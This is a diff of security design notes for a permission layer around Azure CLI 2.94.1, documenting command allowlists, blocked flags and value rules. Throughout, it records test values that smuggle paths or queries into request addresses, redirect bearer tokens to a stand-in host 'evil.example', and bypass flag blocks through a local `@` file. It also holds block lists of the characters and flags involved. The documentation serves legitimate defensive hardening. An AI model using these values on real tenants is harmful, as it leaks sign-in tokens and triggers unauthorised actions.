@@ -227,7 +227,7 @@ Read against the pinned wheels (`azure_cli-2.94.1-py3-none-any.whl`, SHA-256 `51
 | `@-` (alone or attached) | Reads a word from stdin (see `@` arguments below). |
 
 - **Abbreviations.** Neither knack 0.14.0 nor azure-cli-core 2.94.1 sets `allow_abbrev` (`knack/parser.py`, `CLICommandParser.__init__`, passes its keyword arguments to `argparse.ArgumentParser`), so argparse accepts any unique prefix of a long option. Every unique prefix is blocked with the flag: `--p` through `--password` on `ad user update` (no other option of that command starts with `--p`), and `--key-v` through `--key-value` on `ad app create|update` (`--key-` and shorter are ambiguous with `--key-type`, `--key-usage` and `--key-display-name`, and argparse refuses them). Neither option has a short form. `--password=...` and any letter case are matched as well.
-- **`@` arguments.** Two passes replace a word with text before argparse sees it, so the text could be a blocked command, flag or value. azure-cli-core reads `@-` from stdin and `@<path>` from a file, for a whole word or the part after its first `=` (`core/commands/__init__.py` lines 77-111, `_expand_file_prefixed_files`); knack then reads any word starting with `@` as a file (`knack/parser.py`, `_expand_prefixed_files`), flag names included. `runtime.blocked_arg_prefixes: ["@-"]` refuses `@-` alone or attached (after `=`, `:` or a short flag, `--set=@-`, `-o@-`) for every caller, before `az` starts. On a call from elsewhere, `@<path>` cannot leave the call's own empty folder: `@/...`, `@~...` and `@../...` are refused before the call starts. Trade-off, the owner's own machine: a local `@<file>` stays allowed, so `--settings KEY=@Microsoft.KeyVault(...)`, `--query @` and a local `@params.json` keep working.
+- **`@` arguments.** Two passes replace a word with text before argparse sees it, so the text could be a blocked command, flag or value. azure-cli-core reads `@-` from stdin and `@<path>` from a file, for a whole word or the part after its first `=` (`core/commands/__init__.py` lines 77-111, `_expand_file_prefixed_files`); knack then reads any word starting with `@` as a file (`knack/parser.py`, `_expand_prefixed_files`), flag names included. `runtime.blocked_arg_prefixes: ["@-"]` refuses `@-` alone or attached (after `=`, `:` or a short flag, `--set=@-`, `-o@-`) for every caller, before `az` starts. On a call from elsewhere, `@<path>` cannot leave the call's own empty folder: `@/...`, `@~...` and `@../...` are refused before the call starts. At Read-only every `@` word is refused, on the owner's own machine too (`runtime.tier_blocked_arg_prefixes`, below). Trade-off at Standard, on the owner's own machine: a local `@<file>` stays allowed, so `--settings KEY=@Microsoft.KeyVault(...)`, `--query @` and a local `@params.json` keep working.
 - **Left open, by design.** ARM key reads and rotations scoped to one resource (`storage account keys list`, `eventhubs|servicebus|relay ... authorization-rule keys list|renew`, `search service admin-key regenerate`, ...) return keys the signed-in identity's role already reads; they are the same trade-off as `listKeys` above. `ad app owner add` and role assignments are bounded by the profile's own Entra and RBAC rights. ARM template deployments (`deployment group|sub|mg|tenant create --template-uri ...`, `stack ... create`, and templates that use the Microsoft Graph Bicep extension) can still make credentials server-side, bounded by the same rights. So can commands that make a service principal or a credential as one step of a larger setup: `containerapp up --repo` (a GitHub Actions service principal), `mysql|postgres flexible-server deploy setup`, and `aro create`.
 
 ### Live Linux proxy smoke
@@ -273,7 +273,7 @@ The same calls ran as calls from elsewhere on an Apple Silicon Mac (macOS 27.0.1
 
 Before this, a profile kept at Read-only ran anything not blocked: with no `runtime.tier_subcommands.read_only`, Pill relied on the sign-in itself being read-only, and `az login` signs in as the member, with every role they hold. A Read-only grant on a Standard or Admin profile ran nothing at all. Both now run the list, and only the list. It is matched word for word from the call's first word, so flags go after the subcommand.
 
-154 commands:
+159 commands:
 
 - `account`: `show`, `list`, `list-locations`
 - `account management-group`: `list`, `show`
@@ -320,12 +320,13 @@ Before this, a profile kept at Read-only ran anything not blocked: with no `runt
 - `aks nodepool`: `list`, `show`
 - `acr`: `list`, `show`, `show-usage`
 - `acr repository`: `list`, `show`, `show-tags`, `show-manifests`
-- `appservice plan`: `list`
+- `appservice plan`: `list`, `show`
 - `webapp config hostname`: `list`
 - `webapp log deployment`: `list`, `show`
 - `functionapp plan`: `list`, `show`
 - `staticwebapp`: `list`, `show`
 - `container`: `logs`
+- `containerapp logs`: `show`
 - `storage account`: `list`, `show`, `show-usage`
 - `storage container`: `list`, `show`, `exists`
 - `storage blob`: `list`, `show`, `exists`
@@ -333,6 +334,9 @@ Before this, a profile kept at Read-only ran anything not blocked: with no `runt
 - `storage queue`: `list`
 - `storage table`: `list`
 - `keyvault`: `list`, `show`
+- `keyvault secret`: `list`
+- `keyvault key`: `list`
+- `keyvault certificate`: `list`
 - `sql server`: `list`, `show`
 - `sql server firewall-rule`: `list`
 - `sql db`: `list`, `show`, `list-usages`
@@ -361,7 +365,7 @@ Each was looked up in azure-cli 2.94.1's own command table (installed in a clean
 Left to Standard on purpose, because they print a credential or an app's configuration:
 
 - `keyvault secret show`, `storage account keys list`, `webapp|functionapp config appsettings list`, and every other key or connection-string reader.
-- `containerapp show` (`--show-secrets`), `containerapp list`, `containerapp revision list|show`, `container list|show`: environment variables. `container logs` is listed; `containerapp logs show` is not, for its address (below).
+- `containerapp show` (`--show-secrets`), `containerapp list`, `containerapp revision list|show`, `container list|show`: environment variables. `container logs` and `containerapp logs show` are listed: they print whatever was logged.
 - `vm show`, `vm get-instance-view`, `vmss show`: `--include-user-data`.
 - `vm list`, `vmss list`, `vmss list-instances`, `vm extension list`: an extension's `settings`, often a script's command line (`resources[]` and `extensionProfile.extensions[]` in their response schemas). `vm list --show-details` reads each VM with the same call as `vm show` (`vm/custom.py`, `get_vm_details`). `vm list-ip-addresses` and `resource list --resource-type Microsoft.Compute/virtualMachines` stay listed: names, places and addresses.
 - `webapp show`, `functionapp show`: they add the app's whole site configuration (`appservice/custom.py`, `show_app` and `show_functionapp` call `get_configuration`), the same as `webapp config show`. `webapp list --show-details` does that for every app.
@@ -375,23 +379,20 @@ Left to Standard on purpose, because they print a credential or an app's configu
 - `deployment operation group list`: where a deployment ran with debug logging on, each operation's `properties.request` and `properties.response` hold what was sent and answered. Microsoft warns that these can include passwords, secure parameter values and `listKeys` results, and names this command as the way to read them (https://learn.microsoft.com/en-us/azure/azure-resource-manager/troubleshooting/enable-debug-logging).
 - `deployment group|sub list|show`: Microsoft's Azure Threat Research Matrix names `az deployment group list` as a way to read secrets out of the deployment history (AZT605.3, https://microsoft.github.io/Azure-Threat-Research-Matrix/CredentialAccess/AZT605/AZT605-3/). ARM masks `secureString` and `secureObject`, but a parameter or an output declared as a plain `string` is printed as is (`properties.parameters`, `properties.outputs`). `properties.templateLink` also has a `queryString`, "for example, a SAS token" in the SDK's words, and the `uri` of a linked template can carry one; whether ARM strips it from these answers was not seen. `group show`, and `resource list` for each resource, give the provisioning state.
 
-Left to Standard because an argument can aim the call elsewhere. azure-cli puts some values into the request's address as typed, so a `/`, `?` or `..` in one changes which resource, or which host, is called. Every line below was run on 2.94.1 with a made-up sign-in and every request caught before it left:
+Left to Standard because an argument can aim the call elsewhere, and another listed command shows the same:
 
-- `containerapp logs show`: `-n` goes into a `POST`. `-n "ca1/stop?api-version=2024-03-01&x="` sent `POST .../containerApps/ca1/stop`.
 - `ad group member check`: `--member-id` goes into a Microsoft Graph `POST`. `../users/<id>/revokeSignInSessions?x=` sent `POST /v1.0/users/<id>/revokeSignInSessions`. `ad group member list` shows a group's members.
 - `policy assignment show`: `--scope` and `-g` reach any resource, and the answer is printed: a deployment's plain-string parameters, for one. `policy assignment list` has no such argument.
-- `appservice plan show`: `--name` does the same, and this command prints the answer whole. `../../Microsoft.App/containerApps/<name>?api-version=...&x=` printed another resource. `functionapp plan show` reads the same plan and escapes the name.
 - `lock show`: `--parent` does the same, `properties` included. `lock list` gives each lock's level and notes.
-- `keyvault secret|key|certificate list`: `--vault-name`, `--hsm-name` and `--id` choose the host. `--vault-name "evil.example?"` sent the request to `evil.example`. That host's `401` names the token it wants, and az sent it: a bearer token for `management.azure.com`, the member's whole Azure sign-in. `keyvault list|show` go through ARM and escape the name.
-- `acr manifest list-metadata`: it also takes the registry as an address, a word with no flag, and that way skips the check `-r` makes of the name. `'evil%2eexample\.azurecr.io/r'` sent the request to `evil.example`. When that host's `401` named `https://evil%2eexample\.azurecr.io/oauth2/token`, az sent the member's token for container registries to it. A flag rule cannot see such a word, so the command is dropped. `acr repository show-manifests --detail` reads the same list and checks the name.
+- `acr manifest list-metadata`: `acr repository show-manifests --detail` reads the same list and checks the registry's name.
 
-**Output sweep.** The answer of each of the 170 commands then listed was read field by field at 2.94.1, by type and never by name: every string that is not a fixed set of values, every map, and every free-form value. 54 commands carry their response schema in the CLI, and it was walked in code. The others call a function, which was read. Where it returns a management SDK model or one of the CLI's own schemas, that was walked the same way, in the package versions 2.94.1 pins; the storage and Key Vault commands, `vm list-skus`, `vm list-ip-addresses`, `vm image list`, `account show|list` and `version` were read by hand, in the classes and functions that shape their output. Some print JSON as the service sends it, with no schema in the CLI. For those the service's own description was read: Microsoft Graph's reference for the credentials on `ad app|sp` (the other `ad` objects were not read field by field), the 2021-07-01 registry API for `acr repository ...` and `acr manifest list-metadata` (since dropped), the App Service plan model for `appservice plan show` (since dropped), and Kudu's `DeployResult` and `LogEntry` for `webapp log deployment ...`. The two `logs` commands (`containerapp logs show` since dropped) print whatever was logged. Seven commands were dropped for what they print; nine more were dropped later for an argument that can aim the call elsewhere (both above).
+**Output sweep.** The answer of each of the 170 commands then listed was read field by field at 2.94.1, by type and never by name: every string that is not a fixed set of values, every map, and every free-form value. 54 commands carry their response schema in the CLI, and it was walked in code. The others call a function, which was read. Where it returns a management SDK model or one of the CLI's own schemas, that was walked the same way, in the package versions 2.94.1 pins; the storage and Key Vault commands, `vm list-skus`, `vm list-ip-addresses`, `vm image list`, `account show|list` and `version` were read by hand, in the classes and functions that shape their output. Some print JSON as the service sends it, with no schema in the CLI. For those the service's own description was read: Microsoft Graph's reference for the credentials on `ad app|sp` (the other `ad` objects were not read field by field), the 2021-07-01 registry API for `acr repository ...` and `acr manifest list-metadata` (since dropped), the App Service plan model for `appservice plan show`, and Kudu's `DeployResult` and `LogEntry` for `webapp log deployment ...`. The two `logs` commands print whatever was logged. Seven commands were dropped for what they print. Nine more were dropped later for an argument that can aim the call elsewhere, and five of those are back now that such a value is refused (below): `appservice plan show`, `containerapp logs show` and `keyvault secret|key|certificate list`. Their answers were in this sweep.
 
 What stays listed prints no password, key, token, connection string, environment variable or user data that the sweep could find. These print text as its author wrote it, so a secret typed there shows:
 
 - `policy assignment list` (`parameters{}.value`, `metadata`), `policy definition list|show` (`policyRule`, `parameters{}.defaultValue`, `externalEvaluationEnforcementSettings.endpointSettings.details`) and `policy state list` (`policyAssignmentParameters`, `policySetDefinitionParameters`, `effectiveParameters`): policy parameters have no secret type.
 - `vmss get-instance-view --instance-id`: `extensions[].statuses[].message` and `substatuses[].message`, which hold what a custom script printed (https://learn.microsoft.com/en-us/troubleshoot/azure/virtual-machines/windows/debug-customscriptextension-runcommand-scripts). It is kept as a log is.
-- `container logs`, `webapp log deployment list|show`: whatever the application or the build logged, and commit messages.
+- `container logs`, `containerapp logs show`, `webapp log deployment list|show`: whatever the application or the build logged, and commit messages.
 - `servicebus queue|topic list|show`, `eventhubs eventhub list|show`: `userMetadata`, where the SDK says "user-defined configuration settings can be stored".
 - `storage container|blob|share|queue`: `metadata`, always on `show`, and on `list` with `--include-metadata` (`--include m` for blobs, `--include t` for their index tags).
 - `network dns|private-dns record-set list`: record values, private zones and TXT records included, and `metadata`.
@@ -413,30 +414,63 @@ Fields that look like credentials and are not printed:
 
 Personal details stay listed: `ad user|group member|signed-in-user` (names, emails, phone numbers), `role assignment list` (`principalName`), `account show|list` (the signed-in user), `consumption budget list` (`contactEmails`), `apim list|show` (`publisherEmail`), `webapp log deployment` (commit authors), administrators' login names on `sql`, `postgres` and `mysql`, and `createdBy` wherever a command prints `systemData`.
 
-**Arguments that can still aim a read elsewhere.** These stay listed. Each puts a value into a `GET` address as typed, on the same host, under the sign-in's own rights, so it can read another object but cannot write. Where a line says what is printed, the test's answer carried made-up fields and the output was searched for them. A rule that refuses such a value (`/`, `?`, `#`, `%`, `..`) needs a new manifest field and is tracked on its own:
+### Values that aim a call elsewhere (2026-12-29)
 
-- `ad user show --id`: `../applications/<id>` reads another Graph object and prints it whole. The block on the words `keyCredentials` and `passwordCredentials` does not hold there: `key%43redentials` passes it, and Graph reads it as `keyCredentials`, a certificate's public part.
-- `role assignment list` (`-g`, and `--scope` in part: az refuses a scope of the wrong shape), `role definition list` (the same two), `monitor metrics list|list-definitions` (`--resource`, `--resource-type`): the answer is read as that command's own kind of object. `role definition list` printed nothing of another one. The other three stopped with an error on the test's made-up answer, so what they would print of a real one was not seen.
-- `lock list` (`--parent`, and `--resource-name` given as a longer resource ID without `-g`): another resource's top-level fields (tags, kind) are printed, not its `properties`.
-- `webapp log deployment list|show` (`-n`, `-g`): only the check for a Flex Consumption plan uses the value as typed. The call that finds the log's host escapes it.
-- `acr repository show|show-tags|show-manifests` (`--repository`, `--image`): another path on the same registry, with a token asked for that repository name alone. `-n` and `--suffix` are checked, and these commands take no address, so the host cannot change.
-- `storage ... --snapshot`, `--sas-token`: extra query words on a read of the account the caller named.
+azure-cli 2.94.1 writes some values into the address it calls as typed, so a `/`, `?`, `#` or `..` in one changes what is read, and sometimes which host is called. `%` counts too: Python's `requests` turns `%2e%2e` back into `..` and then resolves it, and `key%43redentials` passes a rule on the word `keyCredentials`. Three rules in the manifest hold these. The plugin runner, the hub and the node each apply them, to calls on the member's own machine and from elsewhere.
 
-This list comes from giving every text flag of the 163 commands then listed a value holding `/`, `?` and `&`, and another holding a different host, and reading each request az made. That run missed the words given without a flag, which is how `acr manifest list-metadata` stayed listed until a review tried one. The CLI's source declares 27 commands that take such a word (`.positional(` in `azure/cli/command_modules`); with that one dropped, none is listed. The run changes one argument at a time, so it shows what it found, not that nothing else exists.
+**At Read-only, `runtime.blocked_flag_value_substrings`** refuses `?`, `#`, `%`, `\` and `..` in each value below, and `/` too where the value is one name:
 
-**One listed read sends a write of its own.** `account management-group list|show` first send `POST /subscriptions/<id>/providers/Microsoft.Management/register`, which registers the management groups service for the signed-in subscription, unless `--no-register` is given. No argument chooses the address, and the call makes, changes or deletes nothing else, so both stay listed.
+| Command | Values | Without the rule |
+|---|---|---|
+| `ad user show` | `--id` (`#` is allowed: az encodes a guest's `#EXT#`) | `../applications/<id>` read another Graph object and printed it whole. |
+| `role assignment list`, `role definition list` | `--scope`, `-g` | Another resource, read as that command's own kind of object. |
+| `tag list` | `--resource-id` | Any resource, printed whole. |
+| `lock list` | `--parent`, `--resource-type`, `--resource-name` | Another resource's top-level fields. |
+| `monitor metrics list`, `list-definitions` | `--resource`, `--resource-type`, `--resource-parent`, `--resource-namespace`, `-g` | Another resource, read as metrics. |
+| `policy state list`, `summarize` | `--resource`, `--resource-type`, `--parent`, `--namespace` | `<vm id>/deallocate?api-version=...&x=/y` sent `POST .../virtualMachines/<vm>/deallocate`. |
+| `webapp log deployment list`, `show` | `-n`, `-g`, `--deployment-id` | `../settings?x=` read the app's settings from Kudu and printed them. |
+| `acr repository show`, `show-tags`, `show-manifests` | `--repository`, `--image` | Another path on the same registry. |
+| `appservice plan show` | `-n`, `-g`, `--ids` (`[` is refused too: az joins the words from a lone `[` to its `]` into one JSON text, so an ID could sit in a word read as another flag's. The cost: no JSON array of IDs) | Any resource, printed whole. |
+| `containerapp logs show` | `-n`, `-g`, `--revision`, `--replica`, `--container` | `ca1/stop?api-version=...&x=` sent `POST .../containerApps/ca1/stop`. |
+
+What is left of each address is fixed, so a plain `/` in a resource ID or a type still ends at the same kind of object.
+
+**At every level, a value typed in one of these flags sends the member's token, or a request signed with an account's key, to Azure's own hosts alone.** The exception is a local `@<file>` at Standard and Admin: az reads flags and values from the file, and no rule here reads what is in it. `keyvault secret show @f`, with `--id=https://evil.example/...` in `f`, still sends a token there. Unheld, each of these sent the token to `evil.example`, except where its row says a signature:
+
+| Values | Rule |
+|---|---|
+| `keyvault ... --vault-name`, `--hsm-name`; `synapse ... --workspace-name`; `dls ... --account`, `-n` | A name: `/`, `?`, `#`, `%`, `\`, `@` and `:` are refused. |
+| `vm secret ... --keyvault` | A name or a resource ID: the same, but `/` is allowed and `..` is not. |
+| `keyvault <data commands> --id` | `runtime.flag_value_hosts`: `*.vault.azure.net` or `*.managedhsm.azure.net`. |
+| `storage ... --blob-endpoint`, `--queue-endpoint`, `--table-endpoint`, `--blob-url` | `*.core.windows.net` or `*.storage.azure.net`. |
+| `storage account\|directory\|file\|share ... --file-endpoint`; `storage file upload --file-url` | The same. Both send the token only with `--auth-mode login` and `--enable-file-backup-request-intent` (or `--backup-intent`) together, so a run that changed one argument at a time missed them. |
+| `batch ... --account-endpoint`; `appconfig ... --endpoint`, `--src-endpoint`, `--dest-endpoint` | `*.batch.azure.com`; `*.azconfig.io`. |
+| `storage account encryption-scope list --marker` | `management.azure.com`: the marker is the next page's whole address. |
+| `storage logging\|metrics\|cors ... --service-endpoint` | `*.core.windows.net` or `*.storage.azure.net`. Sent a request signed with the account's key, which az fetches itself: not the key, not the token. |
+| `cosmosdb database\|collection ... --url-connection` | `*.documents.azure.com`. The same kind of signature. |
+| `acr manifest ... <registry address>`, given without a flag | Any word holding `.azurecr.io` is refused. This form skips the check `-r` makes of the name, so `'evil%2eexample\.azurecr.io/r'` went to `evil.example`. `-r <name> -n <repository>` does the same. |
+
+The cost at Standard: a storage account behind the member's own domain, the Azurite emulator by endpoint, and a sovereign cloud's hosts are refused. `--connection-string` still reaches the first two; it sends only what the caller put in it. Pill's proxy does not do this job: it does not hold a call on the member's own machine, and it names `*.scm.azurewebsites.net`, where anyone can have a site.
+
+**At Read-only, `runtime.tier_blocked_arg_prefixes` refuses every `@` word**, alone or after `=`. az puts a file's text in place of `@<file>` before it reads its flags, so a file could hold a flag or a value the rules above refuse. At Standard a local `@<file>` is in use (`@params.json`), so there the rules hold what is typed, not what is read from a file. A call from elsewhere cannot name a file outside its own empty folder.
+
+**Every spelling.** argparse takes any unique start of a long flag, so each rule names the shortest one (`abbrev_from`), worked out from the option names of every command in az's own parser. Where another option of the same commands is a start of the flag (`--resource` for `--resource-type`), the rule begins after it.
+
+**How this was checked.** az 2.94.1 ran with a made-up sign-in and every request was caught before it left; nothing reached Azure. Every text argument of all 6,271 commands (those Pill blocks left out) was given three values naming another host: about 145,000 calls, 709 of them sent the token there, and the rules refuse all 709. Every text argument of the Read-only commands and of the nine once dropped was given nine such values, 5,940 calls. What the rules let through was read by hand: the four commands still left to Standard, a `/` with the rest of the address fixed, a `#` in `ad user show --id` (it cuts nothing off), and the caller's own `--sas-token`.
+
+What this does not show:
+
+- One argument was changed at a time, and a command that stops early for want of another value was not followed further. Values inside JSON, a file or an encoded word were not tried, except the paging tokens below.
+- A value of exactly `..` is resolved away even where az escapes it, so `functionapp plan show -n ..` asks for the group's `Microsoft.Web` provider. It drops one part of the address and adds none; no listed command printed another resource by it.
+- `cosmosdb database|collection` with a hostile `--name` and no `-g` builds a host from that name. az then fetches no key of its own, so what it signs with is a key the caller gave or configured. With `-g` it first asks Azure for that account's keys, and by the source stops when there is no such account. It is at Standard only and is not held here.
+- `storage remove|copy`, `storage blob sync` and `storage fs directory upload|download` take `--service-endpoint` too. All five are blocked at every level (`runtime.blocked_subcommands`), so no call reaches it. They also build the address they hand AzCopy without it: run with `evil.example` in it and a stand-in for AzCopy, each named the account's own address. So it is not held there.
+
+**One listed read sends a write of its own.** `account management-group list|show` first send `POST /subscriptions/<id>/providers/Microsoft.Management/register`, which registers the management groups service for the signed-in subscription, unless `--no-register` is given. `--subscription` picks which of the member's own subscriptions is registered: az refuses one they are not signed in to. Nothing else chooses the address, and the call makes, changes or deletes nothing else, so both stay listed.
 
 **Flags.** Each is blocked at Read-only (`runtime.blocked_flags`, `tier: read_only`), in every spelling 2.94.1 was seen to accept:
 
-- `policy state list|summarize --resource` (no shorter spelling: `--resource-type` makes them ambiguous). It goes into a `POST` address as typed: `<vm id>/deallocate?api-version=...&x=/y` sent `POST .../virtualMachines/<vm>/deallocate`. It also carried `$expand` past the block below. The other arguments (`-g`, `-m`, the policy names) are escaped; `--namespace`, `--resource-type` and `--parent` are not, but are used only with `--resource`. The cost: states are read by group, subscription or policy, not for one resource; `--filter "resourceId eq '...'"` does that.
 - `policy state list --expand`, `--e` onward. `PolicyEvaluationDetails` adds the values a policy compared (`policyEvaluationDetails.evaluatedExpressions[].expressionValue`, any JSON, in azure-mgmt-policyinsights 1.1.0b4). Those are the resource's own settings, which can be ones left out above, such as an extension's `settings` or a container's environment. Microsoft says a secret value shows as asterisks (https://learn.microsoft.com/en-us/azure/governance/policy/how-to/determine-non-compliance), but not what counts as one. The cost: at Read-only the reason a resource fails a policy is not shown, only that it does.
-- `webapp log deployment show --deployment-id`, `--dep` onward. `../settings?x=` read `/api/settings` on the app's Kudu site, its app settings, and `../vfs/site/wwwroot/appsettings.json?x=` a file; both answers are printed. Without the flag the latest deployment's log is shown.
-- `tag list --resource-id`, `--r` onward: it reads any resource, and the answer is printed. Without it, the subscription's tag names and values are listed.
-- `storage ... --blob-endpoint`, `--file-endpoint`, `--queue-endpoint`, `--table-endpoint` and `--blob-url`. With `--auth-mode login` the member's storage token went to whatever host was named (`--blob-endpoint https://evil.example`); without it, az fetched the account's key and signed the request with it. `--file-endpoint` failed before any request to the named host, and is blocked with the others. An account is still named with `--account-name`, which az checks. `--connection-string` can name a host too, but sends only what the caller put in it.
-
-Calls from elsewhere go through Pill's proxy, which refuses hosts `permissions.network` does not name. It names `*.scm.azurewebsites.net`, where anyone can have a site, and it does not hold a call on the member's own machine, so the blocks do not lean on it.
-
-**A local `@<file>` gets past these flag blocks.** az puts the file's text in place of the word before it reads flags (see `@` arguments above), and Pill checks the words as they were typed. With `--resource=<vm id>/deallocate?api-version=...&x=/y` in a file, `policy state list @/tmp/f` sent the `POST` that block is there to stop, and the blocks on `--deployment-id`, `tag list --resource-id` and `--blob-endpoint` were passed the same way. So on the member's own machine the blocks stop a flag that is typed, not one that is read from a file. On a call from elsewhere they hold: `@/...`, `@~...` and `@../...` are refused, and `@-` is refused everywhere. The command list itself holds in both places, since its words must be typed. Refusing `@` words at Read-only alone needs a new manifest rule, and is tracked with the value rule above.
+- `--next-token`, `--n` onward, on every command. It is base64 text that holds the next request's whole address, so no rule on a value can read it. az checks that the host is one of Azure's own, so no token leaks, but any address there will do: `policy assignment list --max-items 5 --next-token <token>` read the deployment history and printed a deployment's plain-string parameters. Without it az reads every page itself. The cost: `--n` for `--name` must be written out.
 
 **`--debug` is blocked at every level**, with `--d`, `--de`, `--deb` and `--debu`. It logs each Microsoft Graph request that `az ad` makes, and the answer: address, headers and body (`core/util.py`, `_log_request`, `_log_response`). At 2.94.1 the `Authorization` header is cut to at most 20 characters there, so no whole token is printed; the rest is not cut. No use is lost: of the 6,271 commands in the table none has an option named `--d`, `--de`, `--deb` or `--debu`, or one that starts with `--deb`, so each of those spellings is `--debug` or is refused as ambiguous.
 
